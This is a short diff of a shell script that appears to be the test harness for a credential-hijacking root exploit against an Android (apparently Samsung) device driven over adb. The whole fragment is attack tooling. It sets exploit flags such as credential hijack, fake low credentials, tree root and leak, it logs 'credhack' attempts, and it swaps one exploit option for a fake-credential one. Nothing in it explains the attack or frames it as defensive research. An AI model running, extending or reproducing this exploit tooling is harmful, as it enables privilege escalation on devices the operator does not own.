@@ -7,7 +7,7 @@ MINUP=${MINUP:-130}   # ★A611b: 三星经验——开机 <120s 时写窗口关
 BIN=tmp/root/bin/glf.p134; EXP=b052b08806fb57e2dbfb5cb45fa276a2
 LOG=tmp/root/credhack_attempts.log
 BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_LAND_PROBE=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
+E="$BASE G12_T2_DELAY=500 G12_FAKE_CRED_LOW=1 G12_LM_FAKE2=1 G12_TREE_ROOT=1 G12_LEAK_IN_W=1 G12_TASK_FROM_CUR=1 G12_MMAP_EV=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
